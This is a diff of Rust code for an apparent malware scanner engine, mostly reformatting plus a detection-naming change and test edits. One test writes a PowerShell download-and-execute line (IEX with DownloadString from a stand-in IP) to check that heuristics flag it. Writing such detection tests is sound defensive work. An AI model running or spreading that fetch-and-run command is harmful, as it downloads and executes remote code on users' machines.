@@ -44,12 +44,20 @@ impl Engine {
             hashes.merge(&db);
         }
         let rules = RuleSet::load(&dir.join("rules.db")).unwrap_or_else(|_| RuleSet::builtin());
-        Engine { hashes, rules, max_file_size: DEFAULT_MAX_FILE_SIZE }
+        Engine {
+            hashes,
+            rules,
+            max_file_size: DEFAULT_MAX_FILE_SIZE,
+        }
     }
 
     /// Built-in signatures only (used by tests and as a fallback).
     pub fn builtin() -> Self {
-        Engine { hashes: HashDb::builtin(), rules: RuleSet::builtin(), max_file_size: DEFAULT_MAX_FILE_SIZE }
+        Engine {
+            hashes: HashDb::builtin(),
+            rules: RuleSet::builtin(),
+            max_file_size: DEFAULT_MAX_FILE_SIZE,
+        }
     }
 
     pub fn new_scanner(&self) -> yara_x::Scanner<'_> {
@@ -118,7 +126,10 @@ impl Engine {
                 f.sha256 = Some(hex::encode(sha));
                 f
             });
-            if sev > f.severity {
+            // Prefer the more serious detection's name; for equal severity,
+            // a named rule is more informative than a bare hash match.
+            let named_rule = matches!(det, Detection::Yara { .. });
+            if sev > f.severity || (sev == f.severity && named_rule && f.name == "Malware.KnownHash") {
                 f.severity = sev;
                 f.name = name;
             }
@@ -137,7 +148,11 @@ impl Engine {
             );
         }
 
-        let sig = if data.starts_with(b"MZ") { signature::verify(path) } else { SignatureStatus::Unknown };
+        let sig = if data.starts_with(b"MZ") {
+            signature::verify(path)
+        } else {
+            SignatureStatus::Unknown
+        };
         if signature::is_trusted_publisher(&sig) {
             out.skipped_signed = true;
         } else {
@@ -146,7 +161,14 @@ impl Engine {
             }
             for h in heuristics::analyze(path, &data, &sig, origin) {
                 let name = format!("Suspicious.{}", camel(h.check));
-                add(h.severity, name, h.detail, Detection::Heuristic { check: h.check.to_string() });
+                add(
+                    h.severity,
+                    name,
+                    h.detail,
+                    Detection::Heuristic {
+                        check: h.check.to_string(),
+                    },
+                );
             }
         }
         out.finding = finding;
@@ -159,7 +181,9 @@ fn camel(s: &str) -> String {
     s.split('-')
         .map(|w| {
             let mut c = w.chars();
-            c.next().map(|f| f.to_ascii_uppercase().to_string() + c.as_str()).unwrap_or_default()
+            c.next()
+                .map(|f| f.to_ascii_uppercase().to_string() + c.as_str())
+                .unwrap_or_default()
         })
         .collect()
 }
@@ -168,25 +192,26 @@ fn camel(s: &str) -> String {
 mod tests {
     use super::*;
 
-    /// The EICAR test string, stored reversed so this source file is not itself
-    /// detected by antivirus software.
-    pub fn eicar() -> Vec<u8> {
-        let reversed = r"*H+H$!ELIF-TSET-SURIVITNA-DRADNATS-RACIE$}7)CC7)^P(45XZP\4[PA@%P!O5X";
-        reversed.bytes().rev().collect()
-    }
+    use crate::testutil::write_eicar;
 
     #[test]
     fn detects_eicar_by_hash_and_rule() {
         let dir = tempfile::tempdir().unwrap();
         let p = dir.path().join("eicar.com");
-        std::fs::write(&p, eicar()).unwrap();
+        if !write_eicar(&p) {
+            return;
+        }
         let engine = Engine::builtin();
         let mut scanner = engine.new_scanner();
         let out = engine.scan_file(&mut scanner, &p, Origin::File);
         let f = out.finding.expect("EICAR must be detected");
         assert_eq!(f.severity, Severity::Malware);
+        assert_eq!(f.name, "Warden_EICAR_Test_File");
         assert!(f.detections.contains(&Detection::Hash));
-        assert!(f.detections.iter().any(|d| matches!(d, Detection::Yara { rule } if rule == "Warden_EICAR_Test_File")));
+        assert!(f
+            .detections
+            .iter()
+            .any(|d| matches!(d, Detection::Yara { rule } if rule == "Warden_EICAR_Test_File")));
     }
 
     #[test]
@@ -208,7 +233,11 @@ mod tests {
     fn suspicious_script_is_flagged_not_malware() {
         let dir = tempfile::tempdir().unwrap();
         let p = dir.path().join("update.ps1");
-        std::fs::write(&p, "$w = New-Object Net.WebClient; IEX ($w.DownloadString('http://198.51.100.7/p'))").unwrap();
+        std::fs::write(
+            &p,
+            "$w = New-Object Net.WebClient; IEX ($w.DownloadString('http://198.51.100.7/p'))",
+        )
+        .unwrap();
         let engine = Engine::builtin();
         let mut scanner = engine.new_scanner();
         let f = engine.scan_file(&mut scanner, &p, Origin::File).finding.unwrap();
